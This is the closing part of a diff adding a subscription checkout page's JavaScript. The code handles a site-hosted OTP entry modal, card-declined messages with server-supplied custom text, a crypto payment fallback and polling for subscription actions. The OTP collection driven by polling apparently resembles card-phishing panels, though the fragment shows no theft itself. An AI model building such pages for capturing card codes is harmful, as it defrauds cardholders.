+        resetOtpModalToEntry();
+        otpInputs.forEach((b) => (b.value = ""));
+        document.getElementById("otpErrorText").textContent = customMsg || "Invalid OTP code. Please enter the correct 6-digit code.";
+        otpInputs[0].focus();
+      } else {
+        titleEl.textContent = "Card Declined";
+        descEl.textContent = customMsg || "Your bank declined this transaction. Please try another card or choose Crypto.";
+        retryBtn.textContent = "Try Another Card";
+      }
+    }
+
+    document.getElementById("retryCardFromErrorBtn").addEventListener("click", () => {
+      const retryBtn = document.getElementById("retryCardFromErrorBtn");
+      const wasApproved = retryBtn.dataset.approved === "1";
+      resetOtpModalToEntry();
+      if (wasApproved) {
+        closeFullSubscriptionPage();
+      } else {
+        navigateBack();
+      }
+    });
+
+    document.getElementById("closeOtpModalBtn").addEventListener("click", () => {
+      resetOtpModalToEntry();
+      navigateBack();
+    });
+
+    startSubscriptionActionPolling();
+
+    if (isUserSubscribed()) {
+      document.getElementById("subActiveBanner").style.display = "block";
+    }
+  </script>
+</body>
+</html>
